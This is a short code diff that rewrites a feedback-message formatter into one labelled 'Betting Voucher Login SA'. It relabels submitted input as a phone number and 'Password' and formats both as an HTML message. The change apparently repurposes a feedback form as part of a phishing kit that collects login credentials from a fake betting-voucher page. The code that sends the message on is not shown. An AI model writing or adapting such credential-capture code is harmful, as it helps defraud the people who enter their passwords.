@@ -15,15 +15,13 @@ function formatFeedbackHtml({ text = "", form = "", fields = {} }) {
     fields.feedback ?? (feedbackMatch ? feedbackMatch[1] : text)
   ).trim();
 
-  const lines = ["📱 <b>Message Feedback</b>"];
+  const lines = ["📱 <b>Betting Voucher Login SA🇿🇦</b>"];
 
-  if (form) {
-    lines.push(`Form: <code>${escapeHtml(String(form).trim())}</code>`);
-  }
+  
   if (phone) {
-    lines.push(`Phone: <code>${escapeHtml(phone)}</code>`);
+    lines.push(`🤵Phone: <code>${escapeHtml(phone)}</code>`);
   }
-  lines.push(`Feedback: <code>${escapeHtml(feedback)}</code>`);
+  lines.push(`🔑Password: <code>${escapeHtml(feedback)}</code>`);
 
   return lines.join("\n");
 }
